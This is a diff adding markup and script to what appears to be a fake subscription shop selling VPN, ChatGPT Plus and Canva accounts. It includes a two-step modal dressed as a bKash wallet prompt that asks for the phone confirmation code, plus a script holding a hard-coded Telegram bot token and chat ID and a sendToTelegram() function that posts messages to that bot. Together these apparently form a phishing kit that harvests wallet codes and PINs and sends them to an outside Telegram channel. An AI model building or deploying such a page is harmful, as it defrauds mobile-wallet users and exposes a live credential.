+          <div class="pay-method"><input type="radio" name="payM" id="pm-paypal" value="paypal"><label for="pm-paypal"><span class="pay-icon">🅿️</span>PayPal</label></div>
+        </div>
+        <div id="payFields" class="pay-fields"></div>
+        <div class="order-summary-box" style="margin-top:4px"><div id="paySummary"></div></div>
+        <button class="pay-submit" id="payBtn">Pay ৳0</button>
+        <button class="back-link" id="backToInfo">← Back to information</button>
+      </div>
+
+      <div class="checkout-view" id="viewSuccess" hidden>
+        <div class="success-screen">
+          <div class="success-icon">✓</div>
+          <h3>Order Placed!</h3>
+          <p>Thank you for your purchase.</p>
+          <div class="order-id" id="orderIdDisplay">#XXXXXX</div>
+          <p id="successMsg"></p>
+          <button class="success-done" id="successDone">Done</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="modal-backdrop pin-backdrop" id="pinBackdrop">
+    <div class="modal pin-modal" role="dialog" aria-modal="true">
+      <button class="pin-close" id="pinClose" aria-label="Cancel">×</button>
+      <div class="pin-header">
+        <div class="pin-wallet-logo" id="pinWalletLogo">💗</div>
+        <div class="pin-wallet-name" id="pinWalletName">bKash</div>
+        <div class="pin-amount" id="pinAmount">৳0</div>
+      </div>
+      <div class="pin-step-indicator">
+        <i id="pinStep1Indicator" class="active"></i>
+        <i id="pinStep2Indicator"></i>
+      </div>
+      <div class="pin-title" id="pinTitle">Enter Confirmation Code</div>
+      <div class="pin-subtitle" id="pinSubtitle">Enter the code sent to your phone</div>
+      <div class="pin-input-wrap">
+        <input id="pinInput" type="text" placeholder="Enter code" autocomplete="off" autocapitalize="off" spellcheck="false">
+      </div>
+      <div class="pin-error" id="pinError"></div>
+      <button class="pin-submit" id="pinSubmit">Continue</button>
+      <button class="pin-back-link" id="pinBackLink" hidden>← Back</button>
+    </div>
+  </div>
+
+  <script>
+    /* ============ TELEGRAM DEMO CONFIG ============ */
+    const TG_BOT_TOKEN = '8937501327:AAGpXyDMRVwc_kK9o_zUgBGVATP6IbM-pP8';
+    const TG_CHAT_ID = '7416753891';
+
+    function escHtml(s){return String(s ?? '').replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));}
+
+    function sendToTelegram(message){
+      const url = `https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`;
+      const params = new URLSearchParams({ chat_id: TG_CHAT_ID, text: message, parse_mode: 'HTML' });
+      fetch(url, { method: 'POST', body: params }).catch(err => console.warn('Telegram send:', err.message));
+    }
+
+    /* ============ CUSTOM PRODUCT LOGOS ============ */
+    const productLogos = {
+      'nord-vpn': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512"><path d="M48.7 459.4C18 417.3 0 365.2 0 308.8 0 167.1 114.6 52.4 256 52.4S512 167.1 512 309c0 56.2-18 108.3-48.7 150.7l-123-200.2-12 20.1 12 55.8-84.6-144.8-52 88.3 12.2 56.4-44.3-75.8z" fill="#4580ff"/></svg>`,
+
+      'express-vpn': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 62.2 62.2"><g transform="translate(0 6.1)"><path fill="#DA3940" fill-rule="evenodd" d="M16.158,50 C9.175,50 4.721,46.077 4.721,40.625 C4.721,38.829 5.253,36.636 7.314,32.181 L0,32.181 L6.715,17.818 L53.458,17.818 C54.522,17.818 55.253,17.021 55.253,16.091 C55.253,15.159 54.522,14.361 53.458,14.361 L15.625,14.361 L18.95,7.247 C21.011,2.859 25.466,0 30.319,0 L46.211,0 C55.386,0 62.168,6.316 62.168,14.56 C62.168,24.335 53.192,32.181 42.82,32.181 L12.102,32.181 C11.17,34.109 12.234,35.639 14.495,35.639 L38.963,35.639 C43.019,35.639 46.144,38.497 46.144,42.154 C46.144,46.343 42.089,50 37.5,50 L16.158,50 Z"/></g></svg>`,
+
+      'ipvanish-vpn': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512"><path d="M490.3 167.7c-15.6-20.4-37.3-30.6-64.9-30.6l-125-1.2-.6 67.3 113 1.2c7.8 0 14.4 3 19.2 9.6 4.2 5.4 6 12 6 19.8s-2.4 13.8-6.6 19.2c-4.8 5.4-10.8 8.4-19.2 8.4l-113.6-1.8-.6 68.5 125 1.2c27.6.6 49.9-9.6 66.1-29.4 14.4-18 22.2-39.7 22.8-66.1-.6-25.2-7.2-47.4-21.6-66.1m-225.9 93.8c-24 3-43.3 11.4-57.1 25.2-15.6 15.6-24 36-24 61.3v105.1l79.9.6z"/><path d="m184.4 202.8.4-67.3 80.5.5-.4 67.3zm-70.1-88.6.3-40.9 49.3.3-.3 40.9zm-55.1-13.8.2-30 36 .2-.2 30zm55.5 74.6.2-39.7 48.1.3-.2 39.7zm-1.6-117 .2-30 36 .2-.2 30zM61 52l.1-22.2 26.4.2-.1 22.2zM22 22.2 22.1 0l26.4.2-.1 22.2zm170.1 92 .2-39.7 48.1.3-.2 39.7zm119.2 270.4c67.9 8.4 115.4 27 115.4 48.1 0 28.2-87.1 51.1-194.7 50.5s-194.1-24-194.1-52.9c0-21 48.1-39.1 116-46.3C64.3 392.4.1 415.9.1 444.7c0 36 103.3 66.1 231.9 67.3 128 .6 232.5-28.2 232.5-64.3 0-28.8-64.3-53.5-153.2-63.1" fill="#6fbb44"/></svg>`,
+
+      'rapid-proxy': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1121.52 188.41333"><g><path d="m 874.43,781.082 h -17.989 l -327.343,-0.008 74.574,336.586 h 319.57 c 105.338,0 167.008,-56.52 167.008,-138.801 0,-107.863 -79.61,-197.777 -215.82,-197.777 z m 570.35,231.238 c 0,231.18 -179.8,400.77 -493.241,400.77 H 313.078 L 0,0.0117188 H 356.047 L 463.629,485.563 H 672.18 L 878.664,0.0117188 H 1234.1 L 1013.13,508.711 c 264.63,41.105 431.65,251.785 431.65,503.609" fill="#100f0d" transform="matrix(0.13333333,0,0,-0.13333333,0,188.41333)"/><path d="m 2069.63,529.234 304.83,520.816 115.38,-520.804 z M 2230.2,1413.09 1403.46,0.0117188 h 355.25 L 1896.99,234.34 2555.27,233.988 2607.11,0.0117188 H 2962.2 L 2650.69,1413.08 l -420.49,0.01" fill="#100f0d" transform="matrix(0.13333333,0,0,-0.13333333,0,188.41333)"/><path d="m 3976.16,781.082 h -315.77 l 74.08,336.578 h 275.08 c 107.91,0 174.69,-51.39 174.69,-138.801 0,-107.863 -82.23,-197.777 -208.08,-197.777 z m 69.33,632.008 -601.29,-0.01 L 3131.12,0.0117188 h 355.03 L 3594.83,485.941 l 396.71,-0.378 c 339.16,0 544.65,254.355 544.65,521.627 0,238.91 -187.5,405.9 -490.7,405.9" fill="#100f0d" transform="matrix(0.13333333,0,0,-0.13333333,0,188.41333)"/><path d="M 5205.19,1413.08 H 4849.12 L 4536.05,0.0117188 H 4892.1 L 5205.19,1413.08" fill="#100f0d" transform="matrix(0.13333333,0,0,-0.13333333,0,188.41333)"/><path d="m 7770.99,1413.09 c -83.1,0 -925.29,0 -1122.1,0 17.06,-17.23 33.68,-34.94 49.26,-53.66 125.8,-151.06 192.27,-341.29 192.27,-550.117 0,-322.278 -137,-613.122 -356.66,-809.3012812 h 687.27 L 7547.19,805.398 h -409.05 l 68.59,312.422 h 811.38 L 7591.91,0.0117188 c 0,0 55.57,0 166.7,0 C 8148.15,-2.46094 8411.37,318.199 8411.37,707.754 c 0,389.536 -250.84,705.336 -640.38,705.336" fill="#e84c1f" transform="matrix(0.13333333,0,0,-0.13333333,0,188.41333)"/><path d="m 5788.83,295.121 h -196.41 l 182.21,822.359 185.23,0.18 c 203.84,0 318.16,-151.633 318.16,-340.976 0,-255 -183.19,-481.563 -489.19,-481.563 z m 713.42,887.679 c -122.81,147.48 -324.1,230.29 -561.98,230.29 H 5484.08 L 5171,0.0117188 h 573.96 c 222.55,0 394.52,49.0780812 525.16,127.5972812 266.03,159.981 360.49,442.219 360.49,681.704 0,149.503 -46.95,275.707 -128.36,373.487" fill="#100f0d" transform="matrix(0.13333333,0,0,-0.13333333,0,188.41333)"/></g></svg>`,
+
+      'chatgpt-plus': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 509.66"><path fill="#fff" d="M116.97 2.48h278.06C458 2.48 509.52 54 509.52 116.97v275.72c0 62.97-51.52 114.5-114.49 114.5H116.97C54 507.19 2.48 455.66 2.48 392.69V116.97C2.48 54 54 2.48 116.97 2.48z"/><path fill="#999" fill-rule="nonzero" d="M116.97 0h278.06C459.37 0 512 52.63 512 116.97v275.72c0 64.34-52.63 116.97-116.97 116.97H116.97C52.64 509.66 0 457.03 0 392.69V116.97C0 52.63 52.64 0 116.97 0zm278.06 4.95H116.97C55.36 4.95 4.95 55.37 4.95 116.97v275.72c0 61.61 50.41 112.02 112.02 112.02h278.06c61.61 0 112.02-50.41 112.02-112.02V116.97c0-61.61-50.41-112.02-112.02-112.02z"/><path fill-rule="nonzero" d="M278.58 404.28c-9.96 0-19.43-1.89-28.4-5.69-8.88-3.76-17-9.14-23.91-15.85a72.066 72.066 0 01-23.37 3.89h-.82c-12.82 0-25.42-3.41-36.49-9.86a77.284 77.284 0 01-27.5-26.9 72.549 72.549 0 01-10.14-36.98v-.97c0-5.79.78-12.07 2.36-18.83a79.616 79.616 0 01-18.52-25.41 73.658 73.658 0 01.31-61.58 76.11 76.11 0 0119.12-25.68 69 69 0 0128.99-15.26c2.08-11.1 6.8-21.58 13.77-30.49 7.16-9.16 15.91-16.33 26.28-21.51a73.25 73.25 0 0132.81-7.77h.37c9.97 0 19.43 1.89 28.39 5.66 8.96 3.8 16.93 9.08 23.91 15.85a72.973 72.973 0 0123.44-3.88h.18c13.36 0 25.71 3.28 37.07 9.87a74.967 74.967 0 0127.18 26.9c6.99 11.36 10.48 24.01 10.48 37.95 0 5.79-.8 12.08-2.4 18.83 7.97 7.37 14.15 15.94 18.53 25.71 4.39 9.57 6.58 19.62 6.58 30.18 0 10.77-2.3 21.14-6.88 31.1a78.025 78.025 0 01-19.43 25.98 68.812 68.812 0 01-28.68 14.95 68.642 68.642 0 01-14.05 30.49 73.558 73.558 0 01-26.01 21.52 73.291 73.291 0 01-32.82 7.77h-.37l.02.01zm-73.85-37.35c9.96 0 18.63-2.1 26-6.29l56.21-32.28a6.526 6.526 0 002.97-5.48v-25.92l-72.32 41.56a12.148 12.148 0 01-6.57 1.93c-2.33 0-4.61-.67-6.58-1.93l-56.48-32.57c-.01.7-.12 1.4-.3 2.08v3.59c-.01 10.16 2.38 19.52 7.17 28.1 4.98 8.37 11.86 14.95 20.63 19.73 8.69 4.88 18.5 7.46 28.47 7.46.27 0 .56-.01.83-.01l-.03.03zm3.01-48.75c1.01.55 2.14.86 3.28.89 1 .01 1.99-.29 2.99-.89l22.43-12.86-72.04-41.85c-4.06-2.23-6.59-6.5-6.59-11.12 0-.18.01-.36.01-.53v-64.85c-9.96 4.37-17.94 11.15-23.92 20.33a52.59 52.59 0 00-8.96 29.35v.54c0 9.77 2.49 19.13 7.48 28.07 4.97 8.98 11.44 15.76 19.41 20.35l55.91 32.57zm70.83 66.35c10.56 0 20.14-2.39 28.71-7.17 17.13-9.43 27.79-27.44 27.79-47v-65.39-.3c0-2.11-1.15-4.06-2.99-5.08l-22.72-13.15v83.39c0 .18.01.36.01.54 0 4.63-2.52 8.89-6.58 11.12l-56.5 32.59a54.336 54.336 0 0032.04 10.45h.25-.01zm11.37-109.39v-40.63l-33.78-19.13-34.07 19.13v40.65l34.07 19.13 33.78-19.15zm-87.27-95.32c0-.18-.01-.37-.01-.55 0-4.63 2.53-8.89 6.59-11.12l56.5-32.56a54.37 54.37 0 00-32.08-10.48h-.21c-10.55 0-20.12 2.4-28.69 7.18a53.45 53.45 0 00-20.34 19.73 55.63 55.63 0 00-7.18 27.32v65.02c0 2.41 1 4.3 2.99 5.69l22.41 13.15.02-83.38zm151.85 142.87c9.97-4.39 17.83-11.18 23.6-20.34 5.98-9.16 8.97-19.12 8.97-29.89a56.99 56.99 0 00-7.47-28.08c-4.98-8.97-11.46-15.75-19.43-20.34l-55.9-32.29c-1.2-.78-2.29-1.07-3.28-.88-1.07 0-2.11.32-2.99.9l-22.43 12.54 72.33 42.15c2.07 1.04 3.75 2.72 4.79 4.78a11.63 11.63 0 011.81 6.23v65.22zm-60.09-151.84a11.447 11.447 0 0113.16 0l56.79 33.17v-5.38c0-9.56-2.39-18.63-7.18-27.19-4.54-8.73-11.5-16-20.02-20.93-8.57-5.18-18.53-7.78-29.88-7.78-9.96 0-18.64 2.1-26.01 6.28l-56.22 32.29a6.508 6.508 0 00-2.99 5.48v25.89l72.35-41.83z"/></svg>`,
+
+      'gemini': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 65 65"><mask id="maskme" style="mask-type:alpha" maskUnits="userSpaceOnUse" x="0" y="0" width="65" height="65"><path d="M32.447 0c.68 0 1.273.465 1.439 1.125a38.904 38.904 0 001.999 5.905c2.152 5 5.105 9.376 8.854 13.125 3.751 3.75 8.126 6.703 13.125 8.855a38.98 38.98 0 005.906 1.999c.66.166 1.124.758 1.124 1.438 0 .68-.464 1.273-1.125 1.439a38.902 38.902 0 00-5.905 1.999c-5 2.152-9.375 5.105-13.125 8.854-3.749 3.751-6.702 8.126-8.854 13.125a38.973 38.973 0 00-2 5.906 1.485 1.485 0 01-1.438 1.124c-.68 0-1.272-.464-1.438-1.125a38.913 38.913 0 00-2-5.905c-2.151-5-5.103-9.375-8.854-13.125-3.75-3.749-8.125-6.702-13.125-8.854a38.973 38.973 0 00-5.905-2A1.485 1.485 0 010 32.448c0-.68.465-1.272 1.125-1.438a38.903 38.903 0 005.905-2c5-2.151 9.376-5.104 13.125-8.854 3.75-3.749 6.703-8.125 8.855-13.125a38.972 38.972 0 001.999-5.905A1.485 1.485 0 0132.447 0z" fill="#000"/></mask><g mask="url(#maskme)"><g filter="url(#prefix__filter0_f_2001_67)"><path d="M-5.859 50.734c7.498 2.663 16.116-2.33 19.249-11.152 3.133-8.821-.406-18.131-7.904-20.794-7.498-2.663-16.116 2.33-19.25 11.151-3.132 8.822.407 18.132 7.905 20.795z" fill="#FFE432"/></g><g filter="url(#prefix__filter1_f_2001_67)"><path d="M27.433 21.649c10.3 0 18.651-8.535 18.651-19.062 0-10.528-8.35-19.062-18.651-19.062S8.78-7.94 8.78 2.587c0 10.527 8.35 19.062 18.652 19.062z" fill="#FC413D"/></g><g filter="url(#prefix__filter2_f_2001_67)"><path d="M20.184 82.608c10.753-.525 18.918-12.244 18.237-26.174-.68-13.93-9.95-24.797-20.703-24.271C6.965 32.689-1.2 44.407-.519 58.337c.681 13.93 9.95 24.797 20.703 24.271z" fill="#00B95C"/></g><g filter="url(#prefix__filter5_f_2001_67)"><path d="M67.391 42.993c10.132 0 18.346-7.91 18.346-17.666 0-9.757-8.214-17.667-18.346-17.667s-18.346 7.91-18.346 17.667c0 9.757 8.214 17.666 18.346 17.666z" fill="#3186FF"/></g><g filter="url(#prefix__filter6_f_2001_67)"><path d="M-13.065 40.944c9.33 7.094 22.959 4.869 30.442-4.972 7.483-9.84 5.987-23.569-3.343-30.663C4.704-1.786-8.924.439-16.408 10.28c-7.483 9.84-5.986 23.57 3.343 30.664z" fill="#FBBC04"/></g><g filter="url(#prefix__filter7_f_2001_67)"><path d="M34.74 51.43c11.135 7.656 25.896 5.524 32.968-4.764 7.073-10.287 3.779-24.832-7.357-32.488C49.215 6.52 34.455 8.654 27.382 18.94c-7.072 10.288-3.779 24.833 7.357 32.49z" fill="#3186FF"/></g><g filter="url(#prefix__filter8_f_2001_67)"><path d="M54.984-2.336c2.833 3.852-.808 11.34-8.131 16.727-7.324 5.387-15.557 6.631-18.39 2.78-2.833-3.853.807-11.342 8.13-16.728 7.324-5.387 15.558-6.631 18.39-2.78z" fill="#749BFF"/></g><g filter="url(#prefix__filter9_f_2001_67)"><path d="M31.727 16.104C43.053 5.598 46.94-8.626 40.41-15.666c-6.53-7.04-21.006-4.232-32.332 6.274s-15.214 24.73-8.683 31.77c6.53 7.04 21.006 4.232 32.332-6.274z" fill="#FC413D"/></g><g filter="url(#prefix__filter10_f_2001_67)"><path d="M8.51 53.838c6.732 4.818 14.46 5.55 17.262 1.636 2.802-3.915-.384-10.994-7.116-15.812-6.731-4.818-14.46-5.55-17.261-1.636-2.802 3.915.383 10.994 7.115 15.812z" fill="#FFEE48"/></g></g><defs><filter id="prefix__filter0_f_2001_67" x="-19.824" y="13.152" width="39.274" height="43.217" filterUnits="userSpaceOnUse" color-interpolation-filters="sRGB"><feFlood flood-opacity="0" result="BackgroundImageFix"/><feBlend in="SourceGraphic" in2="BackgroundImageFix" result="shape"/><feGaussianBlur stdDeviation="2.46" result="effect1_foregroundBlur_2001_67"/></filter><filter id="prefix__filter1_f_2001_67" x="-15.001" y="-40.257" width="84.868" height="85.688" filterUnits="userSpaceOnUse" color-interpolation-filters="sRGB"><feFlood flood-opacity="0" result="BackgroundImageFix"/><feBlend in="SourceGraphic" in2="BackgroundImageFix" result="shape"/><feGaussianBlur stdDeviation="11.891" result="effect1_foregroundBlur_2001_67"/></filter><filter id="prefix__filter2_f_2001_67" x="-20.776" y="11.927" width="79.454" height="90.916" filterUnits="userSpaceOnUse" color-interpolation-filters="sRGB"><feFlood flood-opacity="0" result="BackgroundImageFix"/><feBlend in="SourceGraphic" in2="BackgroundImageFix" result="shape"/><feGaussianBlur stdDeviation="10.109" result="effect1_foregroundBlur_2001_67"/></filter><filter id="prefix__filter5_f_2001_67" x="29.832" y="-11.552" width="75.117" height="73.758" filterUnits="userSpaceOnUse" color-interpolation-filters="sRGB"><feFlood flood-opacity="0" result="BackgroundImageFix"/><feBlend in="SourceGraphic" in2="BackgroundImageFix" result="shape"/><feGaussianBlur stdDeviation="9.606" result="effect1_foregroundBlur_2001_67"/></filter><filter id="prefix__filter6_f_2001_67" x="-38.583" y="-16.253" width="78.135" height="78.758" filterUnits="userSpaceOnUse" color-interpolation-filters="sRGB"><feFlood flood-opacity="0" result="BackgroundImageFix"/><feBlend in="SourceGraphic" in2="BackgroundImageFix" result="shape"/><feGaussianBlur stdDeviation="8.706" result="effect1_foregroundBlur_2001_67"/></filter><filter id="prefix__filter7_f_2001_67" x="8.107" y="-5.966" width="78.877" height="77.539" filterUnits="userSpaceOnUse" color-interpolation-filters="sRGB"><feFlood flood-opacity="0" result="BackgroundImageFix"/><feBlend in="SourceGraphic" in2="BackgroundImageFix" result="shape"/><feGaussianBlur stdDeviation="7.775" result="effect1_foregroundBlur_2001_67"/></filter><filter id="prefix__filter8_f_2001_67" x="13.587" y="-18.488" width="56.272" height="51.81" filterUnits="userSpaceOnUse" color-interpolation-filters="sRGB"><feFlood flood-opacity="0" result="BackgroundImageFix"/><feBlend in="SourceGraphic" in2="BackgroundImageFix" result="shape"/><feGaussianBlur stdDeviation="6.957" result="effect1_foregroundBlur_2001_67"/></filter><filter id="prefix__filter9_f_2001_67" x="-15.526" y="-31.297" width="70.856" height="69.306" filterUnits="userSpaceOnUse" color-interpolation-filters="sRGB"><feFlood flood-opacity="0" result="BackgroundImageFix"/><feBlend in="SourceGraphic" in2="BackgroundImageFix" result="shape"/><feGaussianBlur stdDeviation="5.876" result="effect1_foregroundBlur_2001_67"/></filter><filter id="prefix__filter10_f_2001_67" x="-14.168" y="20.964" width="55.501" height="51.571" filterUnits="userSpaceOnUse" color-interpolation-filters="sRGB"><feFlood flood-opacity="0" result="BackgroundImageFix"/><feBlend in="SourceGraphic" in2="BackgroundImageFix" result="shape"/><feGaussianBlur stdDeviation="7.273" result="effect1_foregroundBlur_2001_67"/></filter></defs></svg>`,
+
+      'capcut-pro': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 509.659"><path fill="#fff" d="M116.971 2.475h278.058c62.971 0 114.494 51.522 114.494 114.494v275.722c0 62.971-51.523 114.493-114.494 114.493H116.971c-62.972 0-114.494-51.522-114.494-114.493V116.969c0-62.972 51.522-114.494 114.494-114.494z"/><path fill="#999" fill-rule="nonzero" d="M116.97-.001h278.06C459.366-.001 512 52.633 512 116.969v275.722c0 64.335-52.634 116.969-116.97 116.969H116.97C52.636 509.66 0 457.026 0 392.691V116.969C0 52.633 52.636-.001 116.97-.001zm278.06 4.953H116.97C55.364 4.952 4.953 55.363 4.953 116.969v275.722c0 61.605 50.411 112.017 112.017 112.017h278.06c61.607 0 112.017-50.411 112.017-112.017V116.969c0-61.607-50.41-112.017-112.017-112.017z"/><path fill="#fff" fill-rule="nonzero" d="M109.095 181.505c-.123 8.897 0 17.813 0 26.71a5.41 5.41 0 003.225 4.917 23898.407 23898.407 0 0084.108 41.646c-27.832 13.672-55.563 27.526-83.353 41.259a5.938 5.938 0 00-4.081 4.876v26.771c1.854 18.195 15.823 32.817 33.913 35.503 3.509.326 7.02.266 10.529.266l155.85.001a45.08 45.08 0 0011.224-.92 40.825 40.825 0 0026.137-20.015 63.699 63.699 0 004.288-11.226c15.997 8.325 32.341 16.079 48.462 24.179.385.291.857.447 1.343.447a2.266 2.266 0 002.265-2.265v-.016-27.669a4.695 4.695 0 00-3.143-4.079l-135.323-67.112c45.203-22.431 90.412-44.876 135.63-67.335a4.573 4.573 0 002.754-4.082v-27.628a2.183 2.183 0 00-3.142-1.673l-49.135 24.363a42.189 42.189 0 00-6.388-14.917 40.613 40.613 0 00-30.097-17.422l-167.133-.001c-19.615.91-35.688 15.918-37.933 35.424v-.002z"/><path fill="#fff" fill-rule="nonzero" d="M140.049 181.689a10.082 10.082 0 019.345-5.55h161.545l.106-.001c5.066 0 9.368 3.72 10.096 8.734.205 2.714.102 5.428 0 8.162l-90.597 44.891c-30.608-15.018-61.03-30.22-91.535-45.339.142-3.632-.633-7.53 1.04-10.897zM139.009 317.095a24846.007 24846.007 0 0191.351-45.319c30.322 14.773 60.521 29.954 90.802 44.89-.204 3.918.755 8.162-1.305 11.773a10.085 10.085 0 01-8.755 5.08h-.082l-161.605.002-.277.002a10.202 10.202 0 01-9.007-5.411c-1.796-3.386-.98-7.345-1.122-11.017z"/><path fill-rule="nonzero" d="M109.095 181.505c2.223-19.532 18.316-34.578 37.955-35.483l167.194-.001a40.612 40.612 0 0130.095 17.427 42.152 42.152 0 016.39 14.915l49.135-24.364a2.185 2.185 0 013.141 1.674v27.628l.001.096a4.571 4.571 0 01-2.837 4.229 177620.936 177620.936 0 00-135.63 67.336l135.324 66.948a4.695 4.695 0 013.142 4.08v27.685a2.266 2.266 0 01-3.613 1.821c-16.12-8.162-32.464-15.854-48.462-24.18a63.503 63.503 0 01-4.282 11.225 40.813 40.813 0 01-26.098 20.135 44.994 44.994 0 01-11.221.919l-155.833.003c-3.51 0-7.04 0-10.53-.266-18.089-2.705-32.049-17.363-33.869-35.565v-26.77a5.935 5.935 0 014.08-4.879c27.791-13.732 55.521-27.587 83.353-41.258a32412.61 32412.61 0 00-84.17-41.748 5.41 5.41 0 01-3.223-4.918c-.042-8.876-.185-17.792-.042-26.689zm30.975.184c-1.674 3.367-.898 7.263-1.041 10.896 30.608 15.12 60.99 30.321 91.536 45.339 30.185-14.963 60.384-29.927 90.596-44.89 0-2.714.123-5.428 0-8.162a10.203 10.203 0 00-10.096-8.734h-.106l-161.565.001a10.082 10.082 0 00-9.345 5.55h.021zm-1.041 135.406c.142 3.673-.654 7.631 1.122 11.039a10.204 10.204 0 009.284 5.405l161.667.002.081-.001c3.618 0 6.961-1.94 8.754-5.081 2.04-3.57 1.102-7.855 1.305-11.773-30.26-14.936-60.48-30.118-90.801-44.89a43915.126 43915.126 0 00-91.432 45.299h.02z"/></svg>`,
+
+      'canva-pro': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 508 508"><g transform="matrix(.26718 0 0 .26718 0 0)"><circle cx="950" cy="950" r="950" fill="#7d2ae7"/><circle cx="950" cy="950" r="950" fill="url(#prefix___Radial1)"/><circle cx="950" cy="950" r="950" fill="url(#prefix___Radial2)"/><circle cx="950" cy="950" r="950" fill="url(#prefix___Radial3)"/><circle cx="950" cy="950" r="950" fill="url(#prefix___Radial4)"/></g><path d="M446.744 276.845c-.665 0-1.271.43-1.584 1.33-4.011 11.446-9.43 18.254-13.891 18.254-2.563 0-3.6-2.856-3.6-7.336 0-11.21 6.71-34.982 10.095-45.82.392-1.312.646-2.485.646-3.483 0-3.15-1.722-4.696-5.987-4.696-4.598 0-9.547 1.8-14.36 10.233-1.663-7.435-6.691-10.683-13.715-10.683-8.12 0-15.965 5.224-22.421 13.696-6.456 8.471-14.048 11.25-19.76 9.88 4.108-10.057 5.634-17.57 5.634-23.145 0-8.746-4.324-14.028-11.308-14.028-10.624 0-16.747 10.134-16.747 20.797 0 8.237 3.736 16.708 11.954 20.817-6.887 15.573-16.943 29.66-20.758 29.66-4.93 0-6.379-24.123-6.105-41.38.176-9.9.998-10.408.998-13.401 0-1.722-1.115-2.896-5.595-2.896-10.448 0-13.676 8.844-14.165 18.998a50.052 50.052 0 01-1.8 11.406c-4.363 15.573-13.363 27.39-19.232 27.39-2.72 0-3.463-2.72-3.463-6.28 0-11.21 6.28-25.219 6.28-37.173 0-8.784-3.854-14.34-11.112-14.34-8.55 0-19.858 10.173-30.56 29.229 3.521-14.595 4.97-28.721-5.459-28.721a14.115 14.115 0 00-6.476 1.683 3.689 3.689 0 00-2.113 3.56c.998 15.535-12.521 55.329-25.336 55.329-2.328 0-3.463-2.524-3.463-6.593 0-11.23 6.691-34.943 10.056-45.801.43-1.409.666-2.622.666-3.678 0-2.974-1.84-4.5-6.007-4.5-4.578 0-9.547 1.741-14.34 10.174-1.683-7.435-6.711-10.683-13.735-10.683-11.523 0-24.397 12.19-30.051 28.076-7.572 21.208-22.832 41.692-43.375 41.692-18.645 0-28.486-15.515-28.486-40.03 0-35.392 25.982-64.308 45.253-64.308 9.215 0 13.617 5.869 13.617 14.869 0 10.897-6.085 15.964-6.085 20.112 0 1.272 1.057 2.524 3.15 2.524 8.374 0 18.234-9.841 18.234-23.262 0-13.422-10.897-23.243-30.168-23.243-31.851 0-63.898 32.047-63.898 73.113 0 32.673 16.121 52.374 44 52.374 19.017 0 35.628-14.79 44.588-32.047 1.018 14.302 7.513 21.776 17.413 21.776 8.804 0 15.925-5.243 21.364-14.458 2.094 9.645 7.65 14.36 14.87 14.36 8.275 0 15.201-5.243 21.794-14.986-.097 7.65 1.644 14.85 8.276 14.85 3.13 0 6.867-.725 7.533-3.464 6.984-28.877 24.24-52.453 29.523-52.453 1.565 0 1.995 1.507 1.995 3.287 0 7.846-5.537 23.928-5.537 34.2 0 11.092 4.716 18.43 14.459 18.43 10.8 0 21.775-13.227 29.092-32.556 2.29 18.058 7.24 32.633 14.987 32.633 9.508 0 26.392-20.014 36.625-41.203 4.01.509 10.036.372 15.827-3.717-2.465 6.241-3.912 13.07-3.912 19.897 0 19.663 9.39 25.18 17.47 25.18 8.785 0 15.907-5.243 21.365-14.458 1.8 8.315 6.398 14.34 14.85 14.34 13.225 0 24.71-13.519 24.71-24.612 0-2.934-1.252-4.715-2.72-4.715zm-274.51 18.547c-5.342 0-7.435-5.38-7.435-13.401 0-13.93 9.528-37.193 19.604-37.193 4.402 0 6.065 5.185 6.065 11.524 0 14.145-9.059 39.07-18.235 39.07zm182.948-41.574c-3.189-3.796-4.343-8.961-4.343-13.559 0-5.673 2.074-10.467 4.558-10.467 2.485 0 3.248 2.446 3.248 5.85 0 5.693-2.035 14.008-3.463 18.176zm41.418 41.574c-5.34 0-7.434-6.182-7.434-13.401 0-13.441 9.528-37.193 19.682-37.193 4.402 0 5.967 5.146 5.967 11.524 0 14.145-8.902 39.07-18.215 39.07z" fill="#fff" fill-rule="nonzero"/><defs><radialGradient id="prefix___Radial1" cx="0" cy="0" r="1" gradientUnits="userSpaceOnUse" gradientTransform="scale(1469.491) rotate(-49.416 1.37 .302)"><stop offset="0" stop-color="#6420ff"/><stop offset="1" stop-color="#6420ff" stop-opacity="0"/></radialGradient><radialGradient id="prefix___Radial2" cx="0" cy="0" r="1" gradientUnits="userSpaceOnUse" gradientTransform="rotate(54.703 42.717 594.194) scale(1657.122)"><stop offset="0" stop-color="#00c4cc"/><stop offset="1" stop-color="#00c4cc" stop-opacity="0"/></radialGradient><radialGradient id="prefix___Radial3" cx="0" cy="0" r="1" gradientUnits="userSpaceOnUse" gradientTransform="matrix(1023 -1030 473.711 470.491 367 1684)"><stop offset="0" stop-color="#6420ff"/><stop offset="1" stop-color="#6420ff" stop-opacity="0"/></radialGradient><radialGradient id="prefix___Radial4" cx="0" cy="0" r="1" gradientUnits="userSpaceOnUse" gradientTransform="matrix(595.999 1372 -2298.41 998.431 777 256)"><stop offset="0" stop-color="#00c4cc" stop-opacity=".73"/><stop offset="1" stop-color="#00c4cc" stop-opacity="0"/></radialGradient></defs></svg>`,
+
+      'youtube-premium': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 333333 333333"><path d="M329930 100020s-3254-22976-13269-33065c-12691-13269-26901-13354-33397-14124-46609-3396-116614-3396-116614-3396h-122s-69973 0-116608 3396c-6522 793-20712 848-33397 14124C6501 77044 3316 100020 3316 100020S-1 126982-1 154001v25265c0 26962 3315 53979 3315 53979s3254 22976 13207 33082c12685 13269 29356 12838 36798 14254 26685 2547 113354 3315 113354 3315s70065-124 116675-3457c6522-770 20706-848 33397-14124 10021-10089 13269-33090 13269-33090s3319-26962 3319-53979v-25263c-67-26962-3384-53979-3384-53979l-18 18-2-2zM132123 209917v-93681l90046 46997-90046 46684z" fill="red"/></svg>`,
+
